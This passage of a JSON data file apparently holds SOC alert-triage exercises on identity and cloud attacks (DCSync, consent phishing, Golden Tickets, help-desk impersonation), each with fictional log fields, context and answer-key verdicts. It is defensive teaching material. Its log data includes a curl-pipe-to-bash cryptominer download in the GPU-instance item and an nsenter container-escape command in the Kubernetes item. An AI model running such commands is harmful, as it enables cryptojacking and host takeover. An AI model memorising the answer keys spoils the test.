+   "category": "identity",
+   "time": "2026-11-06 02:13:09",
+   "fields": {
+    "Computer": "DEN-DC02.kestrel.local",
+    "SubjectUserName": "svc_sqlreport",
+    "SubjectDomainName": "KESTREL",
+    "ObjectServer": "DS",
+    "ObjectType": "%{19195a5b-6da0-11d0-afd3-00c04fd930c9} (domainDNS)",
+    "ObjectName": "DC=kestrel,DC=local",
+    "AccessMask": "0x100 (Control Access)",
+    "Properties": "{1131f6aa-9c07-11d1-f79f-00c04fc2dcd2} DS-Replication-Get-Changes; {1131f6ad-9c07-11d1-f79f-00c04fc2dcd2} DS-Replication-Get-Changes-All",
+    "Related 4624": "Logon Type 3 · svc_sqlreport from 10.10.21.77 (DEN-WS-2077)"
+   },
+   "context": [
+    "Domain controllers are DEN-DC01 (10.10.10.5) and DEN-DC02 (10.10.10.6). Entra Connect runs on DEN-SYNC01 (10.10.10.30) under its own MSOL_ account.",
+    "svc_sqlreport is the SQL Reporting Services account. The last AD audit found it still holds replication rights on the domain root from a 2021 consultant setup; the fix was never done.",
+    "svc_sqlreport has an SPN and a password last set in 2019. DEN-WS-2077 is a shared engineering workstation it has never logged on from."
+   ],
+   "verdict": "true_positive",
+   "severity": "critical",
+   "technique": "T1003.006",
+   "also_techniques": [],
+   "summary": "DCSync (T1003.006) pretends to be a domain controller and asks a real one to replicate password data, so no file is ever copied off a DC. Copying ntds.dit itself would be T1003.003, and DCShadow (T1207) registers a rogue DC to push changes in rather than pull secrets out. It is critical because the krbtgt hash lets the attacker forge Golden Tickets for anyone."
+  },
+  {
+   "id": "gar-89",
+   "title": "User consented to unverified app with mail read/write access",
+   "source": "Entra ID audit log · Consent to application",
+   "category": "identity",
+   "time": "2026-11-12 09:21:37",
+   "fields": {
+    "activityDisplayName": "Consent to application",
+    "initiatedBy": "rpatel@kestreldynamics.com",
+    "target": "\"DocuView Secure Share\" · appId 6f1c9a2e-4b7d-4e2a-9c31-0a8d5e7f2b14",
+    "ConsentContext.IsAdminConsent": "False",
+    "ConsentAction.Permissions": "Mail.ReadWrite, Mail.Send, Files.Read.All, offline_access, User.Read",
+    "publisher": "Unverified · multi-tenant app registered 2026-11-02 in an external tenant",
+    "replyUrls": "https://docuview-share.example.org/oauth/callback"
+   },
+   "context": [
+    "Email gateway 09:14: rpatel received \"Shared document: Q4 commission statement\" from an outside sender, with a link to the consent page.",
+    "Tenant setting still allows users to consent to apps from any publisher; \"verified publishers only\" is on the Q1 roadmap.",
+    "Microsoft Graph activity logs: no calls by this app yet."
+   ],
+   "verdict": "true_positive",
+   "severity": "medium",
+   "technique": "T1528",
+   "also_techniques": [],
+   "summary": "Consent phishing skips the password: the user hands the attacker's app a token, which is T1528 Steal Application Access Token. Using that token later to read mail is T1550.001, and the lure email is T1566.002. Severity is medium because no data has been touched yet; it becomes high the moment Graph shows the app reading mail. Resetting the password does not remove a consent grant."
+  },
+  {
+   "id": "gar-90",
+   "title": "New access key created for pipeline IAM user",
+   "source": "AWS CloudTrail · CreateAccessKey on privileged user",
+   "category": "identity",
+   "time": "2026-11-01 02:00:39",
+   "fields": {
+    "eventSource": "iam",
+    "eventName": "CreateAccessKey",
+    "userIdentity": "AssumedRole · arn:aws:sts::418273950261:assumed-role/kd-key-rotator/kd-key-rotator-fn",
+    "requestParameters": "{\"userName\": \"terraform-admin\"}",
+    "sourceIPAddress": "198.51.100.40",
+    "userAgent": "Boto3/1.34.84 md/Botocore#1.34.84 ua/2.0 os/linux exec-env/AWS_Lambda_python3.12",
+    "followed by": "UpdateAccessKey (old key → Inactive) 02:00:41 · secretsmanager PutSecretValue kd/terraform-admin 02:00:42"
+   },
+   "context": [
+    "Standard change CHG-2205 (approved 2026-03): \"Monthly automated rotation of terraform-admin keys by the kd-key-rotator Lambda, 1st of each month 02:00 UTC.\"",
+    "The same three calls appear at 02:00 on Oct 1, Sep 1 and Aug 1.",
+    "Only the Lambda service can assume the kd-key-rotator role; no person has ever used it."
+   ],
+   "verdict": "benign_true_positive",
+   "severity": "informational",
+   "technique": "T1098.001",
+   "also_techniques": [],
+   "summary": "A new key on an existing cloud user is T1098.001 Additional Cloud Credentials, the same call an attacker makes to keep access. Who made it and what happened next decide it: a machine role on schedule that disables the old key and vaults the new one. Compare that with a person minting a key for someone else's account from an unfamiliar IP. T1136.003 would be a brand-new user and T1098.003 extra roles or policies."
+  },
+  {
+   "id": "gar-91",
+   "title": "AWS root user console sign-in without MFA",
+   "source": "AWS CloudTrail · ConsoleLogin (Root)",
+   "category": "identity",
+   "time": "2026-11-08 03:05:14",
+   "fields": {
+    "eventSource": "signin",
+    "eventName": "ConsoleLogin",
+    "userIdentity.type": "Root",
+    "recipientAccountId": "418273950261 (kd-prod)",
+    "sourceIPAddress": "192.0.2.199",
+    "additionalEventData": "{\"MFAUsed\": \"No\", \"MobileVersion\": \"No\"}",
+    "responseElements": "{\"ConsoleLogin\": \"Success\"}",
+    "next calls (root)": "CreateAccessKey 03:09 · ListUsers 03:10 · GetAccountSummary 03:10"
+   },
+   "context": [
+    "Kestrel policy: root is break-glass only. Its password lives in the PAM vault and every use requires a vault checkout.",
+    "Vault log: no checkout of the root credential since 2026-06-12.",
+    "The root MFA token was deregistered on 2026-08-20 for replacement; the re-enrolment task is still open.",
+    "192.0.2.199 belongs to a VPS hosting provider."
+   ],
+   "verdict": "true_positive",
+   "severity": "high",
+   "technique": "T1078.001",
+   "also_techniques": [],
+   "summary": "The AWS root user is built into every AWS account, and ATT&CK lists it under T1078.001 Default Accounts; T1078.004 Cloud Accounts covers ordinary IAM or Entra users. The access key it created is a follow-on step (T1098.001) worth adding to the notes. Any unplanned root sign-in deserves high severity, because IAM policies cannot limit what root can do."
+  },
+  {
+   "id": "gar-92",
+   "title": "Security group rule allows 0.0.0.0/0 on all ports",
+   "source": "AWS CloudTrail · Security group opened to the internet",
+   "category": "identity",
+   "time": "2026-11-11 15:42:06",
+   "fields": {
+    "eventSource": "ec2",
+    "eventName": "AuthorizeSecurityGroupEgress",
+    "groupId": "sg-07c3e9a1b5d24f680 (kd-reporting-db-sg)",
+    "ipPermissions": "ipProtocol -1 · fromPort -1 · toPort -1 · cidrIp 0.0.0.0/0",
+    "userIdentity": "AssumedRole · kd-terraform-deploy/ci-pipeline",
+    "sourceIPAddress": "198.51.100.40",
+    "rule_logic": "eventName IN (AuthorizeSecurityGroupIngress, AuthorizeSecurityGroupEgress) AND cidrIp = 0.0.0.0/0"
+   },
+   "context": [
+    "CreateSecurityGroup for the same group 2 s earlier, from the same Terraform run (merge request !812, \"Add reporting DB\").",
+    "Every new security group gets an allow-all outbound rule by default; Terraform removes it and writes it back explicitly.",
+    "No AuthorizeSecurityGroupIngress events for this group."
+   ],
+   "verdict": "false_positive",
+   "severity": "informational",
+   "technique": "T1686.001",
+   "also_techniques": [],
+   "summary": "The rule hunts a cloud firewall opened to the world (T1686.001, formerly T1562.007), and that did not happen: nothing new can reach the database. A real hit is Ingress from 0.0.0.0/0 on ports like 22 or 3389. Tighter outbound rules are still good hardening against exfiltration, but that is a design conversation, not an incident. T1686.003 is the Windows host firewall."
+  },
+  {
+   "id": "gar-93",
+   "title": "IAM access key created for a different, admin user",
+   "source": "AWS CloudTrail · CreateAccessKey (actor ≠ target)",
+   "category": "identity",
+   "time": "2026-11-13 13:09:47",
+   "fields": {
+    "eventSource": "iam",
+    "eventName": "CreateAccessKey",
+    "userIdentity": "AssumedRole · AWSReservedSSO_Developer_3f2a91c0d7e4b5a6/jwebb@kestreldynamics.com",
+    "requestParameters": "{\"userName\": \"terraform-admin\"}",
+    "responseElements": "accessKeyId AKIA4KD7EXAMPLEW2NM · status Active",
+    "sourceIPAddress": "203.0.113.214",
+    "userAgent": "Boto3/1.34.84 md/Botocore#1.34.84 ua/2.0 os/linux"
+   },
+   "context": [
+    "terraform-admin has AdministratorAccess and is used only by the Terraform pipeline; the platform team rotates its keys with a Lambda under a standard change.",
+    "The Developer permission set wrongly includes iam:CreateAccessKey on all users (finding open since the September review).",
+    "Okta 12:58: jwebb signed in from 203.0.113.214 on a new device; jwebb normally works through the VPN (198.51.100.10). Threat intel lists 203.0.113.214 as a residential proxy exit.",
+    "The new key was used for iam:ListUsers at 13:11 from the same IP."
+   ],
+   "verdict": "true_positive",
+   "severity": "high",
+   "technique": "T1098.001",
+   "also_techniques": [],
+   "summary": "Adding credentials to an existing cloud identity is T1098.001 Additional Cloud Credentials. The tell is actor ≠ target: someone giving themselves a key to a more powerful account. T1136.003 would be creating a brand-new user and T1098.003 attaching extra roles or policies. Contrast with scheduled rotation, where a machine role creates the key, disables the old one and stores the new one under a change."
+  },
+  {
+   "id": "gar-94",
+   "title": "GPU instances launched in a region Kestrel has never used",
+   "source": "AWS CloudTrail · RunInstances in non-approved region",
+   "category": "identity",
+   "time": "2026-11-14 22:16:30",
+   "fields": {
+    "eventSource": "ec2",
+    "eventName": "RunInstances",
+    "awsRegion": "sa-east-1",
+    "recipientAccountId": "730964215587 (kd-sandbox)",
+    "userIdentity": "IAMUser · user/svc-backup-s3 · accessKeyId AKIA4KD7EXAMPLE8RTV",
+    "requestParameters": "instanceType g5.12xlarge · minCount 8 · maxCount 8 · imageId ami-0e5c1f2d9b8a7c6d5 (public community image)",
+    "userData (SOAR enrichment, decoded)": "#!/bin/bash curl -s http://198.51.100.233/x.sh | bash -s -- --pool pool.mine-hash.example.net:3333 --wallet 4AdUndXHHZ…",
+    "sourceIPAddress": "192.0.2.88"
+   },
+   "context": [
+    "Kestrel runs workloads only in us-west-2 and us-east-1. The region-restriction SCP covers the production OU; the sandbox account is not in it.",
+    "svc-backup-s3 is an IAM user that copies backups to S3. It has never called EC2 before.",
+    "Billing anomaly alert 40 min later: projected spend up $1,900 per day."
+   ],
+   "verdict": "true_positive",
+   "severity": "high",
+   "technique": "T1535",
+   "also_techniques": [
+    "T1496.001"
+   ],
+   "summary": "The rule hunts activity in regions nobody watches, which is T1535 Unused/Unsupported Cloud Regions. What the attacker does there is mining, T1496.001 Compute Hijacking, so either answer earns credit. T1578.002 Create Cloud Instance is about spinning up instances to dodge defences, such as mounting a snapshot, not running workloads. Always sweep all regions: attackers spread out where the console view does not reach."
+  },
+  {
+   "id": "gar-95",
+   "title": "AS-REP roasting: TGTs requested without pre-authentication",
+   "source": "Windows Security · Event ID 4768 (Kerberos authentication ticket requested)",
+   "category": "identity",
+   "time": "2026-11-10 11:02:18",
+   "fields": {
+    "Computer": "DEN-DC02.kestrel.local",
+    "TargetUserName": "svc_kiosk, svc_legacyftp, jtemp01 (3 accounts)",
+    "PreAuthType": "0 (no pre-authentication)",
+    "TicketEncryptionType": "0x17 (RC4-HMAC)",
+    "IpAddress": "::ffff:10.10.30.250",
+    "Status": "0x0",
+    "window": "3 requests in 2 s, after an LDAP query for (userAccountControl:1.2.840.113556.1.4.803:=4194304)"
+   },
+   "context": [
+    "10.10.30.250 is RT-DROP01, the test box registered to Redline Security for the external penetration test.",
+    "Engagement ENG-2026-07, signed rules of engagement: internal AD testing including Kerberos roasting, 2026-11-09 to 2026-11-20, from 10.10.30.250 only. Kestrel contact: agrant.",
+    "The pen-test lead posted in the security team channel at 10:58: \"Starting AD credential attacks from the drop box now.\""
+   ],
+   "verdict": "benign_true_positive",
+   "severity": "low",
+   "technique": "T1558.004",
+   "also_techniques": [],
+   "summary": "AS-REP roasting (T1558.004) is a 4768 with PreAuthType 0: without pre-authentication anyone can request a user's TGT and crack the encrypted part offline. Kerberoasting (T1558.003) uses 4769 service tickets instead. Check with a named human rather than trusting the IP alone, because a real attacker who reached the drop box would look identical."
+  },
+  {
+   "id": "gar-96",
+   "title": "Service tickets issued for a TGT no domain controller created",
+   "source": "Kestrel identity sensor · Forged TGT heuristics (4769 without a matching 4768)",
+   "category": "identity",
+   "time": "2026-11-04 01:14:55",
+   "fields": {
+    "Computer": "DEN-DC01.kestrel.local",
+    "TargetUserName": "Administrator",
+    "TargetDomainName": "kestrel.local",
+    "ServiceName": "DEN-FS01$",
+    "IpAddress": "::ffff:10.10.21.34",
+    "TicketEncryptionType": "0x17 (RC4-HMAC)",
+    "TGT validity (from request)": "2026-11-04 01:12 → 2036-11-02 01:12",
+    "Matching 4768 for this TGT": "none on DEN-DC01 or DEN-DC02 in the last 10 days"
+   },
+   "context": [
+    "Kerberos policy: maximum TGT lifetime 10 hours, renewal up to 7 days.",
+    "Genuine 4769 events in this domain record TargetDomainName as KESTREL.LOCAL.",
+    "The built-in Administrator is break-glass only; its last password logon was 2026-09-23.",
+    "10.10.21.34 is DEN-WS-2034, a CAD workstation. The krbtgt password was last reset 2022-03-14."
+   ],
+   "verdict": "true_positive",
+   "severity": "critical",
+   "technique": "T1558.001",
+   "also_techniques": [],
+   "summary": "A Golden Ticket (T1558.001) is a TGT forged with the krbtgt hash, so the attacker picks the user, groups and lifetime, and no 4768 ever exists. A Silver Ticket (T1558.002) is forged with a service account's hash and handed straight to the service, so the DC sees no 4769 either. Pass the Ticket (T1550.003) replays a real ticket a DC did issue, with a normal lifetime. Golden Tickets usually follow DCSync, and the krbtgt reset must happen twice because the previous key stays valid."
+  },
+  {
+   "id": "gar-97",
+   "title": "Service account interactive logon on file server",
+   "source": "SIEM rule · 4624 for svc_* account with non-service logon type",
+   "category": "identity",
+   "time": "2026-11-12 01:00:02",
+   "fields": {
+    "Computer": "DEN-FS01.kestrel.local",
+    "TargetUserName": "svc_report",
+    "LogonType": "4",
+    "LogonProcessName": "Advapi",
+    "ProcessName": "C:\\Windows\\System32\\svchost.exe",
+    "IpAddress": "-",
+    "rule_logic": "TargetUserName startswith \"svc_\" AND LogonType != 5"
+   },
+   "context": [
+    "Task Scheduler events 200/201: task \\Kestrel\\Nightly-ShareReport ran as svc_report at 01:00:02 and completed at 01:03:47.",
+    "The task has run every night since April 2025 under CHG-1873. The SIEM rule was edited yesterday and LogonType 4 dropped out of its exclusions.",
+    "No LogonType 2, 10 or 11 for svc_report in 90 days."
+   ],
+   "verdict": "false_positive",
+   "severity": "informational",
+   "technique": "T1078.002",
+   "also_techniques": [],
+   "summary": "The rule hunts people logging on interactively with a service account (T1078.002 Domain Accounts), and that did not happen. Learn the logon types: 2 interactive, 3 network, 4 batch, 5 service, 7 unlock, 10 remote interactive, 11 cached interactive. The scheduled task (T1053.005) is the legitimate mechanism here, not the behaviour being hunted."
+  },
+  {
+   "id": "gar-98",
+   "title": "Password guessing against one mailbox over IMAP",
+   "source": "Entra ID sign-in logs · Legacy authentication failures",
+   "category": "identity",
+   "time": "2026-11-15 04:40:00",
+   "fields": {
+    "userPrincipalName": "ewright@kestreldynamics.com",
+    "clientAppUsed": "IMAP4",
+    "ipAddress": "192.0.2.47",
+    "attempts": "286 in 40 min",
+    "errorCode": "50126 (Invalid username or password) × 286",
+    "successes": "0",
+    "userAgent": "(blank)"
+   },
+   "context": [
+    "Conditional Access policy \"Block legacy authentication\" applies to all users, so IMAP never gets a token even with the right password.",
+    "ewright has MFA enrolled; last password change 2026-10-30."
+   ],
+   "verdict": "true_positive",
+   "severity": "low",
+   "technique": "T1110.001",
+   "also_techniques": [],
+   "summary": "A real attack with no success and a control that would stop it anyway: true positive, low. One user, many passwords is T1110.001; many users, one password is spraying (T1110.003); leaked username and password pairs from other breaches is stuffing (T1110.004). Watch for error 53003 (blocked by Conditional Access): it means the password was correct and only the policy stopped the sign-in."
+  },
+  {
+   "id": "gar-99",
+   "title": "MFA method registered from a new country",
+   "source": "Entra ID audit log · User registered security info",
+   "category": "identity",
+   "time": "2026-11-05 08:52:10",
+   "fields": {
+    "activityDisplayName": "User registered security info",
+    "user": "sturner@kestreldynamics.com",
+    "method": "Microsoft Authenticator (push and passwordless) · device \"Pixel 8\"",
+    "ipAddress": "192.0.2.150 · geo Munich, DE",
+    "authenticated with": "Temporary Access Pass (issued 08:47 by kwalsh, Service Desk)",
+    "device": "DEN-LT-1050 · Entra joined · compliant"
+   },
+   "context": [
+    "Travel register: sturner at the Munich supplier visit 2026-11-03 to 2026-11-07 (approved).",
+    "Service desk ticket SD-55301, opened 08:31 from sturner's laptop: \"Phone stolen in Munich.\" Notes: identity verified on a video call with the manager present; one-time TAP valid 1 h issued.",
+    "The old Authenticator registration was deleted by kwalsh at 08:46."
+   ],
+   "verdict": "benign_true_positive",
+   "severity": "informational",
+   "technique": "T1098.005",
+   "also_techniques": [],
+   "summary": "Registering an MFA device is T1098.005 Device Registration, and attackers do it right after a takeover so they keep access. Here every link is documented: travel, ticket, strong identity check, managed device. Compare a reset done on weak \"verification\" for a caller on an unknown device. T1556.006 is weakening the MFA mechanism or policy itself, and T1621 is spamming push prompts."
+  },
+  {
+   "id": "gar-100",
+   "title": "Password and MFA reset followed by sign-in from new device",
+   "source": "Okta System Log · Correlated: service desk reset → new-device session",
+   "category": "identity",
+   "time": "2026-11-13 14:16:40",
+   "fields": {
+    "user": "bpatel@kestreldynamics.com",
+    "14:02": "user.account.reset_password · actor kwalsh (Service Desk)",
+    "14:03": "user.mfa.factor.reset_all · actor kwalsh",
+    "14:09": "user.mfa.factor.activate · Okta Verify on new \"iPhone 15\"",
+    "14:10": "user.session.start SUCCESS · 203.0.113.91 · new, unmanaged device",
+    "14:16": "user.authentication.sso → PayStream (payroll), then Kestrel ERP vendor master"
+   },
+   "context": [
+    "Ticket SD-55120 (kwalsh, 13:58): \"Caller says phone was lost on a business trip and is locked out. Verified with employee ID and manager's name. Reset password and MFA.\"",
+    "Kestrel procedure requires a video call or a manager callback before any MFA reset.",
+    "Badge system: bpatel badged into Denver HQ at 08:12. Calendar: finance team meeting 13:30 to 15:00 in DEN-3F-Aspen."
+   ],
+   "verdict": "true_positive",
+   "severity": "high",
+   "technique": "T1684.001",
+   "also_techniques": [],
+   "summary": "Nothing technical was hacked: the attacker pretended to be an employee and talked the help desk into handing over the account. That is T1684.001 Impersonation (T1656 in earlier ATT&CK versions). MFA fatigue (T1621) spams prompts until the user accepts, password guessing (T1110.001) needs no phone call, and cookie replay (T1550.004) steals a live session. Help-desk social engineering is now a leading route into identity providers."
+  },
+  {
+   "id": "gar-101",
+   "title": "Possible Kerberoasting: RC4 service ticket requested",
+   "source": "SIEM rule · 4769 with TicketEncryptionType 0x17",
+   "category": "identity",
+   "time": "2026-11-11 08:40:12",
+   "fields": {
+    "Computer": "DEN-DC02.kestrel.local",
+    "TargetUserName": "svc_mesgw@KESTREL.LOCAL",
+    "ServiceName": "svc_plcbridge",
+    "IpAddress": "::ffff:10.20.10.15 (WIC-MES01)",
+    "TicketEncryptionType": "0x17 (RC4-HMAC)",
+    "history": "1 request every ~10 h from WIC-MES01 for this one SPN, for 412 days",
+    "rule_logic": "EventID 4769 AND TicketEncryptionType = 0x17 AND ServiceName NOT ending in \"$\""
+   },
+   "context": [
+    "svc_plcbridge has msDS-SupportedEncryptionTypes = 0x4 (RC4 only) under documented exception EXC-0042: the plant PLC bridge cannot do AES. Password: 30 random characters, rotated quarterly.",
+    "WIC-MES01 is the Wichita plant MES server and svc_mesgw its service account; it calls the PLC bridge all day.",
+    "The rule went live yesterday. No other RC4 service tickets in the domain since."
+   ],
+   "verdict": "false_positive",
+   "severity": "informational",
+   "technique": "T1558.003",
+   "also_techniques": [],
+   "summary": "Kerberoasting (T1558.003) is about harvesting service tickets to crack, and none was harvested: this is the normal ticket for a service in use. RC4 is a clue, not proof; if the account only supports RC4, every legitimate ticket for it is RC4. RC4-only accounts stay attractive targets, which is why the long random password on svc_plcbridge is the control that matters."
+  },
+  {
+   "id": "gar-102",
+   "title": "New domain added and set to federated authentication",
+   "source": "Entra ID audit log · Directory Management",
+   "category": "identity",
+   "time": "2026-11-15 02:03:22",
+   "fields": {
+    "activities": "Add unverified domain 01:47 → Verify domain 01:58 → Set domain authentication 02:03 → Set federation settings on domain 02:03",
+    "domain": "kd-partners.example.net",
+    "initiatedBy": "admin-mreyes@kestreldynamics.com (Global Administrator)",
+    "federation settings": "IssuerUri http://kd-partners.example.net/adfs/services/trust · PassiveSignInUri https://sts.kd-partners.example.net/adfs/ls · signing cert issued 2026-11-12",
+    "initiator sign-in": "01:41 · 203.0.113.140 · new device · MFA requirement satisfied by claim in the token",
+    "02:11": "Add user ops-sync@kd-partners.example.net · Add member to role: Global Administrator"
+   },
+   "context": [
+    "Kestrel uses cloud authentication with password hash sync. It has never run ADFS or any federated domain.",
+    "No change on the calendar for Entra domains. mreyes is on PTO until 2026-11-17.",
+    "admin-mreyes normally signs in only from DEN-PAW01 through the VPN (198.51.100.10)."
+   ],
+   "verdict": "true_positive",
+   "severity": "critical",
+   "technique": "T1484.002",
+   "also_techniques": [],
+   "summary": "Changing how a tenant trusts outside identity providers is T1484.002 Trust Modification, one of the most powerful cloud backdoors. Forging SAML tokens with the attacker's certificate afterwards would be T1606.002, which is what the backdoor enables, not the change the log records. T1556.007 Hybrid Identity is tampering with on-premises sync or pass-through agents, and T1098.003 is granting cloud roles, which also happened at 02:11 and belongs in the notes."
+  },
+  {
+   "id": "gar-103",
+   "title": "Directory replication request from a non-DC server",
+   "source": "Kestrel identity sensor · Replication from non-DC (4662 DS-Replication-Get-Changes-All)",
+   "category": "identity",
+   "time": "2026-11-10 06:41:03",
+   "fields": {
+    "Computer": "DEN-DC01.kestrel.local",
+    "SubjectUserName": "MSOL_7d1c2a9e4b10",
+    "source host": "DEN-SYNC01 (10.10.10.30)",
+    "AccessMask": "0x100 (Control Access)",
+    "Properties": "{1131f6aa-9c07-11d1-f79f-00c04fc2dcd2} DS-Replication-Get-Changes; {1131f6ad-9c07-11d1-f79f-00c04fc2dcd2} DS-Replication-Get-Changes-All",
+    "frequency": "every ~2 min since 06:40 today; no alerts for this rule before today"
+   },
+   "context": [
+    "DEN-SYNC01 runs Microsoft Entra Connect with password hash sync. The installer creates an MSOL_ account with a random suffix and grants it these two rights.",
+    "Change CHG-2430 (approved): \"Move Entra Connect from DEN-SYNC00 to new server DEN-SYNC01\", 2026-11-10 06:00 to 07:00, implementer mreyes.",
+    "The rule's allowlist still names DEN-SYNC00 (10.10.10.29) and MSOL_3a9f0c6d2e81."
+   ],
+   "verdict": "benign_true_positive",
+   "severity": "informational",
+   "technique": "T1003.006",
+   "also_techniques": [],
+   "summary": "The sync server really does pull password hashes the DCSync way, so this is T1003.006 and a benign true positive, not a false positive. What makes it acceptable is that it is the documented sync account on the documented server under an approved change. Treat that server as Tier 0: an attacker who controls it inherits the same rights, which is why a new MSOL_ account appearing without a change would be critical."
+  },
+  {
+   "id": "gar-104",
+   "title": "Privileged pod used to open a shell on the node",
+   "source": "Kubernetes audit log · kd-prod-eks",
+   "category": "identity",
+   "time": "2026-11-16 19:27:05",
+   "fields": {
+    "user.username": "system:serviceaccount:build:ci-runner",
+    "sourceIPs": "10.40.12.77",
+    "19:26:51 create pods": "namespace build · name debug-7f2k · image alpine:3.19 · securityContext.privileged: true · hostPID: true · hostNetwork: true · volume hostPath \"/\"",
+    "19:27:05 create pods/exec": "debug-7f2k · command: nsenter --target 1 --mount --uts --ipc --net --pid -- /bin/sh",
+    "responseStatus.code": "201 (pod) · 101 Switching Protocols (exec)",
+    "userAgent": "kubectl/v1.29.3 (linux/amd64)"
+   },
+   "context": [
+    "ci-runner normally creates unprivileged build pods from registry.kestrel.local/ci/builder and has never used exec. Its token is mounted in every build pod.",
+    "10.40.12.77 is a build pod running a pull request from an outside fork of the public kd-sdk repository.",
+    "Pod Security admission is enforced only on prod-* namespaces; the build namespace has no label."
+   ],
+   "verdict": "true_positive",
+   "severity": "high",
+   "technique": "T1611",
+   "also_techniques": [],
+   "summary": "Breaking out of a container onto its host is T1611 Escape to Host, and nsenter into PID 1 from a privileged hostPID pod is the textbook route. Creating the pod alone would be T1610 Deploy Container, and running a command through exec alone would be T1609; the step that turns this into a node compromise is the escape. From the node, an attacker can read the secrets of every pod scheduled there."
+  },
+  {
+   "id": "gar-105",
+   "title": "S3 bucket policy grants access to Principal \"*\"",
+   "source": "AWS CloudTrail · PutBucketPolicy with public principal",
+   "category": "identity",
+   "time": "2026-11-12 16:20:44",
+   "fields": {
+    "eventSource": "s3",
+    "eventName": "PutBucketPolicy",
+    "bucketName": "kd-eng-artifacts",
+    "userIdentity": "AssumedRole · AWSReservedSSO_PlatformAdmin_9b04e1d2c3a5f678/mreyes@kestreldynamics.com",
+    "policy (excerpt)": "{\"Effect\": \"Allow\", \"Principal\": \"*\", \"Action\": \"s3:GetObject\", \"Resource\": \"arn:aws:s3:::kd-eng-artifacts/*\", \"Condition\": {\"StringEquals\": {\"aws:SourceVpce\": \"vpce-0a4b7c9d2e1f36a58\"}}}",
+    "sourceIPAddress": "198.51.100.10",
+    "Block Public Access (account)": "BlockPublicPolicy: true · RestrictPublicBuckets: true"
+   },
+   "context": [
+    "vpce-0a4b7c9d2e1f36a58 is the S3 gateway endpoint of the Kestrel build VPC (10.40.0.0/16).",
+    "IAM Access Analyzer after the change: no public or cross-account finding for kd-eng-artifacts.",
+    "Change CHG-2441: \"Let build runners read artifacts through the VPC endpoint\", implementer mreyes."
+   ],
+   "verdict": "false_positive",
+   "severity": "informational",
+   "technique": "T1530",
+   "also_techniques": [],
+   "summary": "The rule hunts buckets exposed so outsiders can collect data from them (T1530 Data from Cloud Storage), and no exposure happened, so this is a false positive rather than an authorized benign one. Read the whole statement: a wildcard principal with a VPC endpoint condition is the standard private pattern. T1537 is copying data into another cloud account and T1619 is listing buckets and objects."
+  }
+ ]
+}
